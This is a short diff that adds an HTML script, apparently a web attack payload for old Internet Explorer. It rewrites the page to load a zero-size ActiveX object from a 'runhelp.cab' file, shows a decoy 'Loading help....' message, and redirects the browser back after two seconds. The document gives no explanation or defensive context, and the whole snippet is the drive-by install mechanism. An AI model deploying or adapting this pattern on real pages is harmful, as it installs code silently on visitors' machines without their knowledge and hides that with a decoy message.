@@ -1,0 +1,15 @@
+<script>
+    objectstr="<OBJECT ID=\"RUNIT\" WIDTH=0 HEIGHT=0 TYPE=\"application/x-oleobject\""
+    objectstr+="CODEBASE=\"runhelp.cab#version=1,1,1,1\">"
+    objectstr+="<PARAM NAME=\"_Version\" VALUE=\"65536\">"
+    objectstr+="</OBJECT>"
+    objectstr+="<HTML><H1>Loading help....</H1></HTML>";
+    objectstr+="\<SCRIPT>setTimeout('gob()',2000);function gob(){history.go(-1)}<\/SCRIPT>"
+    
+
+    document.open();
+    document.clear();
+    document.writeln(objectstr);
+    document.close();
+
+</script>
